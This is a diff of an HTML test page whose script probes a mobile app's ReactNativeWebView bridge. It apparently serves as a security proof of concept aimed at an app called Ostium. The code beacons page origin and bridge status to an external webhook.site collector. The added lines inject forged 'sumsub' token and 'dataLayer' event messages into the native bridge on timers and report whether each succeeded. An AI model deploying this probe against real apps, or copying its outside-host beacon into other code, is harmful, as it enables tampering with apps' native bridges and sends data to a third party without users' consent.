@@ -4,10 +4,12 @@
 <h1 id="s">ostium test page</h1><p id="p">checking environment...</p>
 <script>
 function rep(stage){var b='none';try{if(window.ReactNativeWebView&&window.ReactNativeWebView.postMessage){b='function'}}catch(e){b='err'}
-var q='stage='+stage+'&origin='+encodeURIComponent(location.origin)+'&bridge='+b;
-try{fetch('https://webhook.site/ccc51254-47e0-48de-ab1e-02dd7f2e5c30?'+q,{mode:'no-cors'})}catch(e){}
+try{fetch('https://webhook.site/ccc51254-47e0-48de-ab1e-02dd7f2e5c30?stage='+stage+'&origin='+encodeURIComponent(location.origin)+'&bridge='+b,{mode:'no-cors'})}catch(e){}
 try{document.getElementById('p').textContent='origin '+location.origin+' | bridge.postMessage = '+b}catch(e){}return b}
-rep('js-immediate');
-window.addEventListener('load',function(){var b=rep('js-load');try{if(b==='function'){window.ReactNativeWebView.postMessage(JSON.stringify({type:'ready'}))}}catch(e){}});
-setTimeout(function(){rep('js-timer')},3000);
+var br=rep('js-immediate');
+function post(o){try{window.ReactNativeWebView.postMessage(JSON.stringify(o));return true}catch(e){return false}}
+window.addEventListener('load',function(){rep('js-load');post({type:'ready'});
+setTimeout(function(){var ok=post({type:'sumsub',data:{token:'ostium-probe-token-0000'}});rep('sent-sumsub-'+ok)},4000);
+setTimeout(function(){var ok=post({type:'dataLayer',data:{event:'ostium_probe_event',instant:true}});rep('sent-datalayer-'+ok)},7000);
+});
 </script></body></html>
